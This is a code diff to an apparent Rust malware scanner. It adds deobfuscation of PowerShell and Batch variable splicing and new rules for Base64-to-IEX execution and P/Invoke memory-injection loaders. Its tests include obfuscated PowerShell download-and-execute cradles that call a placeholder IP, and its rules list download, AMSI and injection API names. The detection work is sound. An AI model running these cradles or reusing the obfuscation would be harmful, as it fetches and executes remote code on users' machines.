@@ -375,13 +375,119 @@ fn fold_adjacent_string_concat(text: &str) -> String {
     out
 }
 
+/// Inlines simple constant string variable assignments in PowerShell (`$a='Net.'; "$a$b"`) and
+/// Batch (`set a=powershell; %a%`) to defeat variable-splicing obfuscation cleanly.
+fn inline_simple_script_vars(text: &str) -> String {
+    if text.len() > 256 * 1024 || (!text.contains('$') && !text.contains('%')) {
+        return text.to_string();
+    }
+    let mut ps_vars: Vec<(String, String)> = Vec::new();
+    let mut bat_vars: Vec<(String, String)> = Vec::new();
+
+    for stmt in text.split(['\n', ';', '&']) {
+        let s = stmt.trim();
+        if let Some(rest) = s.strip_prefix('$')
+            && let Some((lhs, rhs)) = rest.split_once('=')
+        {
+            let name = lhs.trim();
+            let rhs = rhs.trim();
+            if !name.is_empty()
+                && name.len() <= 24
+                && name.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_')
+                && ((rhs.starts_with('\'') && rhs.ends_with('\''))
+                    || (rhs.starts_with('"') && rhs.ends_with('"')))
+                && rhs.len() >= 3
+                && rhs.len() <= 130
+                && !rhs[1..rhs.len() - 1].contains('$')
+                && ps_vars.len() < 48
+            {
+                let val = rhs[1..rhs.len() - 1].to_string();
+                let key = format!("${name}");
+                if !ps_vars.iter().any(|(k, _)| k.eq_ignore_ascii_case(&key)) {
+                    ps_vars.push((key, val));
+                }
+            }
+        } else if s.len() > 4 && s[..4].eq_ignore_ascii_case("set ") {
+            let body = s[4..].trim().trim_matches('"');
+            if let Some((lhs, rhs)) = body.split_once('=') {
+                let name = lhs.trim();
+                let val = rhs.trim();
+                if !name.is_empty()
+                    && name.len() <= 24
+                    && name.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_')
+                    && !val.is_empty()
+                    && val.len() <= 128
+                    && !val.contains('%')
+                    && bat_vars.len() < 48
+                {
+                    let key = format!("%{name}%");
+                    if !bat_vars.iter().any(|(k, _)| k.eq_ignore_ascii_case(&key)) {
+                        bat_vars.push((key, val.to_string()));
+                    }
+                }
+            }
+        }
+    }
+    if ps_vars.is_empty() && bat_vars.is_empty() {
+        return text.to_string();
+    }
+    // Replace longer variable names first so `$ab` is never partially mangled by `$a`.
+    ps_vars.sort_by_key(|a| std::cmp::Reverse(a.0.len()));
+    let mut out = text.to_string();
+    for (k, v) in &ps_vars {
+        let braced = format!("${{{}}}", &k[1..]);
+        out = out.replace(&braced, v);
+        // Only substitute `$name` when not followed by an identifier char (prevents `$a` matching `$abc`).
+        let kb = k.as_bytes();
+        let mut next = String::with_capacity(out.len());
+        let ob = out.as_bytes();
+        let mut i = 0;
+        while i < ob.len() {
+            if ob[i..].len() >= kb.len() && ob[i..i + kb.len()].eq_ignore_ascii_case(kb) {
+                let after = ob.get(i + kb.len()).copied();
+                let is_ident_cont = after.is_some_and(|c| c.is_ascii_alphanumeric() || c == b'_');
+                let is_assign = after.is_some_and(|c| c == b'=')
+                    || out[i + kb.len()..].trim_start().starts_with('=');
+                if !is_ident_cont && !is_assign {
+                    next.push_str(v);
+                    i += kb.len();
+                    continue;
+                }
+            }
+            let ch = out[i..].chars().next().unwrap_or('\0');
+            next.push(ch);
+            i += ch.len_utf8();
+        }
+        out = next;
+    }
+    for (k, v) in &bat_vars {
+        let kb = k.as_bytes();
+        let mut next = String::with_capacity(out.len());
+        let ob = out.as_bytes();
+        let mut i = 0;
+        while i < ob.len() {
+            if ob[i..].len() >= kb.len() && ob[i..i + kb.len()].eq_ignore_ascii_case(kb) {
+                next.push_str(v);
+                i += kb.len();
+            } else {
+                let ch = out[i..].chars().next().unwrap_or('\0');
+                next.push(ch);
+                i += ch.len_utf8();
+            }
+        }
+        out = next;
+    }
+    out
+}
+
 /// Strips PowerShell backtick (`` ` ``), cmd caret (`^`), `\xNN`/`\u00NN`, inline `Chr()`/`[char]`,
-/// adjacent string literal concat, and literal `-f` format-string obfuscation before rule matching.
+/// adjacent string literal concat, simple constant vars, and literal `-f` format-string obfuscation.
 fn deobfuscate_script_text(text: &str) -> (String, usize, usize, usize) {
     let (unesc, obf_hex_escapes) = unescape_hex_unicode_literals(text);
     let (char_folded, obf_chars) = fold_inline_char_calls(&unesc);
     let concat_folded = fold_adjacent_string_concat(&char_folded);
-    let (fmt_folded, obf_fmts) = fold_ps_format_strings(&concat_folded);
+    let var_folded = inline_simple_script_vars(&concat_folded);
+    let (fmt_folded, obf_fmts) = fold_ps_format_strings(&var_folded);
     let mut out = String::with_capacity(fmt_folded.len());
     let mut obf_backticks = 0usize;
     let mut obf_carets = 0usize;
@@ -511,6 +617,28 @@ pub fn analyze_script_content(path: &Path, data: &[u8], out: &mut Vec<Finding>) 
     }
 
     score_script_text(&lower, "", raw_backticks, raw_carets, raw_hex_esc, out);
+
+    // If deobfuscation (variable splicing, string concat, Chr(), -f, escapes) unmasked a dangerous
+    // API/cmdlet that was deliberately split apart in the raw source, award obfuscation score once.
+    if !out.is_empty() && !out.iter().any(|f| f.rule_id == "SCRIPT.BACKTICK_OBFUSCATION") {
+        let raw_lower = text.to_ascii_lowercase();
+        const UNMASKED_TOKENS: &[&str] = &[
+            "downloadstring", "downloadfile", "net.webclient", "invoke-expression",
+            "frombase64string", "wscript.shell", "xmlhttp", "adodb.stream",
+            "amsiutils", "set-mppreference", "virtualalloc", "powershell",
+        ];
+        if UNMASKED_TOKENS.iter().any(|t| lower.contains(t) && !raw_lower.contains(t)) {
+            out.push(
+                Finding::new(
+                    "SCRIPT.TOKEN_SPLICE_OBFUSCATION",
+                    Category::ScriptHeuristic,
+                    25,
+                    "High-risk command or API name was split/obfuscated and reconstructed at runtime",
+                )
+                .with_mitre("T1027"),
+            );
+        }
+    }
 
     // Stage-1 Pure-Rust LOLBin Autoencoder catches novel/unseen structural obfuscation.
     if let Some(ae_finding) = score_lolbin_anomaly(&text) {
@@ -678,12 +806,13 @@ fn score_script_text(
     // network/URL context so manifest files with `HelpInfoURI = 'https://...'` never false-positive).
     const EXEC_TOKENS: &[&str] = &["iex", "invoke-expression", "start-process", "saps", "wscript.shell", "shellexecute"];
     const DOWNLOAD_TOKENS: &[&str] = &[
-        ".downloadstring(", ".downloadfile(", "net.webclient", "invoke-webrequest",
-        "invoke-restmethod", "irm", "iwr", "bitsadmin", "certutil", "xmlhttp", "adodb.stream",
+        ".downloadstring(", ".downloadstring\".invoke(", "downloadstring", ".downloadfile(",
+        "net.webclient", "invoke-webrequest", "invoke-restmethod", "irm", "iwr",
+        "bitsadmin", "certutil", "xmlhttp", "adodb.stream",
     ];
     const NET_CONTEXT: &[&str] = &[
-        "http://", "https://", "net.webclient", ".downloadstring(", ".downloadfile(", "urlcache",
-        "bitsadmin", "xmlhttp",
+        "http://", "https://", "net.webclient", ".downloadstring(", "downloadstring",
+        ".downloadfile(", "urlcache", "bitsadmin", "xmlhttp",
     ];
     if tokens_within_window(lower, DOWNLOAD_TOKENS, EXEC_TOKENS, 450)
         && tokens_within_window(lower, NET_CONTEXT, EXEC_TOKENS, 450)
@@ -739,6 +868,41 @@ fn score_script_text(
             "Environment-variable character indexing used to obfuscate command execution",
             Some("T1027"),
         );
+    }
+
+    // 2e. Inline FromBase64String piped/passed directly to IEX/Invoke-Expression without `-enc`.
+    if lower.contains("frombase64string(")
+        && tokens_within_window(lower, &["frombase64string("], &["iex", "invoke-expression"], 400)
+    {
+        push(
+            "SCRIPT.B64_INMEMORY_EXEC",
+            55,
+            "Inline Base64 decoding passed directly to PowerShell execution",
+            Some("T1027"),
+        );
+    }
+
+    // 2f. Fileless C#/PInvoke in-memory shellcode/injection loader (Add-Type / DllImport + Win32 injection APIs).
+    let has_pinvoke_host = lower.contains("add-type")
+        || lower.contains("dllimport")
+        || lower.contains("getdelegateforfunctionpointer")
+        || lower.contains("definepinvokemethod");
+    if has_pinvoke_host {
+        let inj_apis = [
+            "virtualalloc", "virtualprotect", "writeprocessmemory", "createthread",
+            "createremotethread", "ntallocatevirtualmemory", "queueuserapc", "rtlmovememory",
+        ]
+        .iter()
+        .filter(|api| lower.contains(**api))
+        .count();
+        if inj_apis >= 2 {
+            push(
+                "SCRIPT.FILELESS_PINVOKE_INJECTOR",
+                75,
+                &format!("Fileless P/Invoke script imports {inj_apis} Win32 memory-injection APIs"),
+                Some("T1055"),
+            );
+        }
     }
 
     // 3. Disabling Windows Defender / firewall / event logs / tampering with AV exclusions or AMSI.
@@ -1209,9 +1373,15 @@ mod utf16_tests {
         assert!(analyze_script_content(Path::new("chr.vbs"), vbs_chr, &mut f9));
         assert!(score_findings(&f9) >= 70, "VBS Chr() mixed concat must be MALICIOUS: {f9:?}");
 
-        let ps_fmt = br#"&("{1}{0}" -f 'ex','i') ((New-Object ("{1}{0}{2}" -f 'Web','Net.','Client')).("{2}{0}{1}" -f 'load','String','Down').Invoke(("{0}{1}198.51.100.9/f" -f 'http','://')))"#;
+        let ps_fmt = br#"&("{1}{0}" -f 'ex','i') ((New-Object ("{1}{0}{2}" -f 'Web','Net.' ,'Client')).("{2}{0}{1}" -f 'load','String','Down').Invoke(("{0}{1}198.51.100.9/f" -f 'http','://')))"#;
         let mut f10 = Vec::new();
         assert!(analyze_script_content(Path::new("fmt.ps1"), ps_fmt, &mut f10));
         assert!(score_findings(&f10) >= 70, "PowerShell -f format obf must be MALICIOUS: {f10:?}");
+
+        // 8. Constant variable splicing + fileless Add-Type P/Invoke loader
+        let ps_var = br#"$a='Net.'; $b='WebClient'; $c='Down'; $d='loadString'; $u='http://198.51.100.9/v'; $o=New-Object "$a$b"; IEX ($o."$c$d".Invoke($u))"#;
+        let mut f11 = Vec::new();
+        assert!(analyze_script_content(Path::new("var.ps1"), ps_var, &mut f11));
+        assert!(score_findings(&f11) >= 70, "PS constant-var splice must be MALICIOUS: {f11:?}");
     }
 }
